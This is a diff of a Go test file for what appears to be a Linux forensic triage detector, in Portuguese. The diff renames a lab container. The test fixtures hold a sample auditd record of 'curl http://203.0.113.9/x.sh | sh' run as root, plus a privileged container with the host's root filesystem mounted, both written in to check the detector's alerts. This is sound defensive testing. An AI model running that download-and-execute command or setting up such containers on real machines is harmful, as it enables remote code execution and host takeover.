@@ -9,8 +9,8 @@ import (
 )
 
 const inspecaoDocker = `[
- {"Id":"aaaaaaaaaaaaaaaaaaaaaaaa","Name":"/triagem-lab","Created":"2027-01-10T12:01:00.5Z","Path":"/triagem-lab","Args":[],
-  "State":{"Status":"created","StartedAt":"0001-01-01T00:00:00Z"},"Config":{"Image":"triagem-lab:vazia"},
+ {"Id":"aaaaaaaaaaaaaaaaaaaaaaaa","Name":"/bemtevi-lab","Created":"2027-01-10T12:01:00.5Z","Path":"/bemtevi-lab","Args":[],
+  "State":{"Status":"created","StartedAt":"0001-01-01T00:00:00Z"},"Config":{"Image":"bemtevi-lab:vazia"},
   "HostConfig":{"Privileged":true,"NetworkMode":"default","Binds":["/:/hospedeiro"]},"Mounts":[]},
  {"Id":"bbbbbbbbbbbbbbbbbbbbbbbb","Name":"/agente","Created":"2027-01-09T08:00:00Z","Path":"/bin/agente","Args":["--porta","9100"],
   "State":{"Status":"running","StartedAt":"2027-01-09T08:00:01Z"},"Config":{"Image":"exemplo/agente:1"},
@@ -41,7 +41,7 @@ func TestSessoesAuditdEDocker(t *testing.T) {
 		t.Fatalf("resumo inesperado: %+v (avisos %v)", l, r.Avisos)
 	}
 	x := l.Execucoes[0]
-	if x.Comando != "bash -c curl http://203.0.113.9/x.sh | sh" || x.AUID != "1000" || x.UID != "0" || x.Pasta != "/home/ana" || x.Programa != "/usr/bin/bash" || x.ChaveRegr != "triagem-lab" {
+	if x.Comando != "bash -c curl http://203.0.113.9/x.sh | sh" || x.AUID != "1000" || x.UID != "0" || x.Pasta != "/home/ana" || x.Programa != "/usr/bin/bash" || x.ChaveRegr != "bemtevi-lab" {
 		t.Errorf("execução auditada: %+v", x)
 	}
 	regras := map[string]string{}
@@ -52,7 +52,7 @@ func TestSessoesAuditdEDocker(t *testing.T) {
 	}
 	esperado := map[string]string{
 		"lnx.auditd.comando Comando suspeito registrado pelo auditd: bash -c curl http://203.0.113.9/x.sh | sh": "alta",
-		"lnx.docker.raiz_montada Contêiner com a raiz da máquina montada: triagem-lab":                          "alta",
+		"lnx.docker.raiz_montada Contêiner com a raiz da máquina montada: bemtevi-lab":                          "alta",
 		"lnx.docker.privilegiado Contêiner em modo privilegiado: agente":                                        "média",
 		"lnx.docker.soquete Contêiner com acesso ao soquete do Docker: painel":                                  "baixa",
 	}
